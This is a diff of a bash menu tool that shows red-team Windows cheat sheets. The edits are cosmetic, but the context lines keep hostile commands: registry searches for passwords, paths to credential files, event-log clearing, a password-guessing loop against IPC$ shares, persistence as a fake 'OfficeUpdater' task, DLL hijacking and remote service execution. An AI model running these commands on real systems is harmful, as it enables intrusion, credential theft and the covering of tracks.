@@ -5,17 +5,17 @@ red_windows() {
     while true; do
         local c
         c=$(dialog --backtitle "$(backtitle)" \
-            --title "  🪟 RED — Windows  " \
-            --menu "\n  Windows Enumeration & Exploitation:\n" 22 65 9 \
-            "1" "  🔎  Situational Awareness" \
-            "2" "  👤  User & Account Enum" \
-            "3" "  🌐  Network Info & Config" \
-            "4" "  🗂️   Data Mining & Files" \
-            "5" "  🏛️   Active Directory Enum" \
-            "6" "  ⚙️   Registry & Misc Config" \
-            "7" "  💾  Persistence — User & System Level" \
-            "8" "  📜  Scripting — PowerShell & Batch" \
-            "9" "  🏃  Remote Execution" \
+            --title " Red team: Windows " \
+            --menu "\n  Choose one:\n" 22 65 9 \
+            "1" "Situational awareness" \
+            "2" "Users and accounts" \
+            "3" "Network settings" \
+            "4" "Data mining and files" \
+            "5" "Active Directory" \
+            "6" "Registry and other settings" \
+            "7" "Persistence, for a user and for the system" \
+            "8" "Scripting: PowerShell and batch" \
+            "9" "Remote execution" \
             3>&1 1>&2 2>&3) || return 0
         case "$c" in
             1) _red_win_situ ;;
@@ -31,10 +31,8 @@ red_windows() {
     done
 }
 
-_red_win_situ() { show_page "Windows — Situational Awareness" \
-"═══════════════════════════════════════════════════════════════
-  Windows — Situational Awareness                      [RED]
-═══════════════════════════════════════════════════════════════
+_red_win_situ() { show_page "Windows: situational awareness" \
+"  Windows: situational awareness
 
   OS INFORMATION
     ver
@@ -70,10 +68,8 @@ _red_win_situ() { show_page "Windows — Situational Awareness" \
     query session
     query user"; }
 
-_red_win_users() { show_page "Windows — User & Account Enum" \
-"═══════════════════════════════════════════════════════════════
-  Windows — User & Account Enum                        [RED]
-═══════════════════════════════════════════════════════════════
+_red_win_users() { show_page "Windows: users and accounts" \
+"  Windows: users and accounts
 
   CURRENT USER
     echo %USERNAME%
@@ -111,10 +107,8 @@ _red_win_users() { show_page "Windows — User & Account Enum" \
     runas /user:<DOMAIN>\\<USER> cmd.exe
     runas /user:<DOMAIN>\\<USER> /netonly cmd.exe"; }
 
-_red_win_net() { show_page "Windows — Network Info & Configuration" \
-"═══════════════════════════════════════════════════════════════
-  Windows — Network Info & Configuration               [RED]
-═══════════════════════════════════════════════════════════════
+_red_win_net() { show_page "Windows: network settings" \
+"  Windows: network settings
 
   INTERFACE INFO
     ipconfig /all
@@ -156,10 +150,8 @@ _red_win_net() { show_page "Windows — Network Info & Configuration" \
     netsh interface portproxy delete v4tov4 \\
       listenport=3000 listenaddress=1.1.1.1"; }
 
-_red_win_data() { show_page "Windows — Data Mining & Files" \
-"═══════════════════════════════════════════════════════════════
-  Windows — Data Mining & Files                        [RED]
-═══════════════════════════════════════════════════════════════
+_red_win_data() { show_page "Windows: data mining and files" \
+"  Windows: data mining and files
 
   FILE SEARCHING
     dir /a /s /b C:\\*pdf*
@@ -198,10 +190,8 @@ _red_win_data() { show_page "Windows — Data Mining & Files" \
     C:\\Windows\\repair\\SAM
     %APPDATA%\\Microsoft\\Windows\\PowerShell\\PSReadline\\ConsoleHost_history.txt"; }
 
-_red_win_ad() { show_page "Windows — Active Directory Enum" \
-"═══════════════════════════════════════════════════════════════
-  Windows — Active Directory Enum                      [RED]
-═══════════════════════════════════════════════════════════════
+_red_win_ad() { show_page "Windows: Active Directory" \
+"  Windows: Active Directory
 
   NET.EXE ENUMERATION
     net localgroup administrators
@@ -220,10 +210,10 @@ _red_win_ad() { show_page "Windows — Active Directory Enum" \
     dsquery computer -limit 0 > computers.txt
 
   ACTIVE DIRECTORY EXPLOITATION CHECKLIST
-    [ ] Windows hashes are NOT salted → test password reuse
+    [ ] Windows hashes are NOT salted, so test password reuse
     [ ] Domain service accounts may have weak/old passwords
     [ ] Enterprise Admin can traverse forest domains
-    [ ] Separation of privilege? Workstation admin ≠ Domain admin?
+    [ ] Separation of privilege? Is a workstation admin also a domain admin?
     [ ] Check for AS-REP roastable accounts (no pre-auth)
     [ ] Check for Kerberoastable SPNs
 
@@ -240,10 +230,8 @@ _red_win_ad() { show_page "Windows — Active Directory Enum" \
     # Import ZIP to BloodHound
     # Find Shortest Path to Domain Admin"; }
 
-_red_win_reg() { show_page "Windows — Registry & Misc Config" \
-"═══════════════════════════════════════════════════════════════
-  Windows — Registry & Misc Config                     [RED]
-═══════════════════════════════════════════════════════════════
+_red_win_reg() { show_page "Windows: registry and other settings" \
+"  Windows: registry and other settings
 
   SEARCH REGISTRY FOR PASSWORDS
     reg query HKLM /f password /t REG_SZ /s
@@ -285,13 +273,11 @@ _red_win_reg() { show_page "Windows — Registry & Misc Config" \
     wevtutil qe Application /c:20 /rd:true /f:text
     Clear-EventLog -LogName Application,Security"; }
 
-_red_win_persist() { show_page "Windows — Persistence Techniques" \
-"═══════════════════════════════════════════════════════════════
-  Windows — Persistence Techniques                     [RED]
-═══════════════════════════════════════════════════════════════
+_red_win_persist() { show_page "Windows: persistence techniques" \
+"  Windows: persistence techniques
 
   USER-LEVEL PERSISTENCE (no admin needed)
-  ─────────────────────────────────────────
+  ────────────────────────────────────────
   SCHEDULED TASK (daily at 9AM)
     schtasks /Create /F /SC DAILY /ST 09:00 \\
       /TN OfficeUpdater /TR <FILE>
@@ -306,7 +292,7 @@ _red_win_persist() { show_page "Windows — Persistence Techniques" \
     %SystemDrive%\\Users\\<USER>\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup
 
   SYSTEM-LEVEL PERSISTENCE (admin required)
-  ──────────────────────────────────────────
+  ─────────────────────────────────────────
   SCHTASKS ON BOOT (runs as SYSTEM)
     schtasks /Create /F /RU system /SC ONLOGON \\
       /TN OfficeUpdater /TR <FILE>
@@ -325,15 +311,13 @@ _red_win_persist() { show_page "Windows — Persistence Techniques" \
   STARTUP DIRECTORY (all users)
     %SystemDrive%\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup
 
-  DLL HIJACK (WptsExtensions — no reboot of svc needed)
+  DLL HIJACK (WptsExtensions: no reboot of svc needed)
     reg query \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Session Manager\\Environment\" /v PATH
     # Copy malicious.dll as WptsExtensions.dll to PATH dir
     # Reboot: schedule service loads it"; }
 
-_red_win_script() { show_page "Windows — PowerShell & Batch Scripting" \
-"═══════════════════════════════════════════════════════════════
-  Windows — PowerShell & Batch Scripting               [RED]
-═══════════════════════════════════════════════════════════════
+_red_win_script() { show_page "Windows: PowerShell and batch scripting" \
+"  Windows: PowerShell and batch scripting
 
   POWERSHELL BASICS
     Stop-Transcript
@@ -390,10 +374,8 @@ _red_win_script() { show_page "Windows — PowerShell & Batch Scripting" \
       net use \\\\<IP>\\IPC\$ /user:<DOMAIN>\\%%N %%P 1>NUL 2>&1 \\
       && echo %%N:%%P >> success.txt"; }
 
-_red_win_remote() { show_page "Windows — Remote Execution" \
-"═══════════════════════════════════════════════════════════════
-  Windows — Remote Execution                           [RED]
-═══════════════════════════════════════════════════════════════
+_red_win_remote() { show_page "Windows: remote execution" \
+"  Windows: remote execution
 
   SC.EXE METHOD (modify service binpath)
     sc \\\\<IP> qc vss
